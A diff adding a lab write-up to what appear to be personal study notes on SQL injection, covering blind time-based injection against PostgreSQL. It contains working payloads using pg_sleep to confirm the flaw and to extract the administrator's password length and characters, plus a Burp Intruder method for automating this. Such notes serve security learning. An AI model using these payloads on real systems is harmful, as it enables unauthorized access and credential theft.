@@ -233,3 +233,16 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 **Key Takeaway:** 
 *   When exploiting error-based SQLi, if the payload gets truncated, check the cookie/header character limit and remove unnecessary characters.
 *   `CAST()` is used in PostgreSQL to force type conversion errors that leak data.
+
+## 🧪 Lab 14: Blind SQL injection with time delays (Practitioner Level)
+**Concept:** Extracting data by causing deliberate time delays in the database response when a certain condition is met. This lab uses PostgreSQL.
+
+**1. Confirm Time Delay Vulnerability:**
+*   Payload: `'||pg_sleep(10)--`
+*   *Note:* The `||` operator is used for string concatenation in PostgreSQL. 
+*   Result: The response took 10 seconds longer than usual, confirming the injection point and the database type (PostgreSQL). The lab was solved immediately as the goal was to cause a time delay.
+
+**2. Extracting Data (If needed for a full data theft):**
+*   Length: `'||(SELECT CASE WHEN (LENGTH(password)=20) THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
+*   Characters: `'||(SELECT CASE WHEN (SUBSTR(password,§1§,1)='§a§') THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
+*   *Note:* To extract the password, we would use Burp Intruder (Cluster Bomb) and filter the results by "Response Time" (looking for the 10-second delays).
